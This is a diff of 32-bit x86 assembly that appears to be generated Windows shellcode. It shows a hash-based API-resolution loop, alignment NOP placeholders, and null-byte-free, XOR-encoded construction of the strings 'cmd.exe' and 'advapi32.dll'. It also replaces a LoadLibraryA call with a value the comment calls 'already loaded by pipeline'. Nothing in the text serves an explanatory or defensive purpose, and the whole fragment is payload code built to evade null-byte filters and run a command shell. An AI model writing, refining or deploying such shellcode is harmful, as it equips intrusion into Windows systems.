@@ -129,6 +129,7 @@ inc_next:
     mov  eax, [ebp-0x14]
     cmp ecx, eax
     jl find_export_loop
+    int3                        ; hash not found
 ; -- Main --
 
 ; __ALIGNMENT_NOPS__
@@ -195,14 +196,31 @@ main:
 
 ; -- String Construction --
 
-; --- cmd: "cmd.exe" (push) ---
-; emit_push: "cmd.exe" (null-safe)
-; ESP = pointer to "cmd.exe\0" after pushes
+; --- advapi_dll: "advapi32.dll" (mov) ---
+    lea  edi, [ebp-0x190]
+; emit_mov: "advapi32.dll" (null-safe)
+; 16 bytes written to [edi]
 
-    push 0x01647964
-    xor  dword ptr [esp], 0x01010101
-    push 0x2e646d63
-    mov  esi, esp        ; ESI = "cmd.exe"
+    mov  eax, 0x61766461
+    mov  [edi], eax
+    mov  eax, 0x32336970
+    mov  [edi+0x4], eax
+    mov  eax, 0x6c6c642e
+    mov  [edi+0x8], eax
+    mov  eax, 0x01010101
+    xor  eax, 0x01010101  ; decode -> 0x00000000
+    mov  [edi+0xc], eax
+
+; --- cmd: "cmd.exe" (mov) ---
+    lea  edi, [ebp-0x198]
+; emit_mov: "cmd.exe" (null-safe)
+; 8 bytes written to [edi]
+
+    mov  eax, 0x2e646d63
+    mov  [edi], eax
+    mov  eax, 0x01647964
+    xor  eax, 0x01010101  ; decode -> 0x00657865
+    mov  [edi+0x4], eax
 
 ; -- Structure Initialization --
 
@@ -236,10 +254,8 @@ wf_hang_1:
 
 wf_entry:
 
-    ; LoadLibraryA(lpLibFileName)
-    lea  eax, [ebp-0x190]
-    push eax                      ; lpLibFileName
-    call dword ptr [ebp-0x28]
+    ; LoadLibraryA(advapi32.dll) elided: already loaded by pipeline
+    mov  eax, [ebp-0x24]
     mov  [ebp-0x3c], eax
     ; -> advapi_base
     mov  eax, 0x01010181
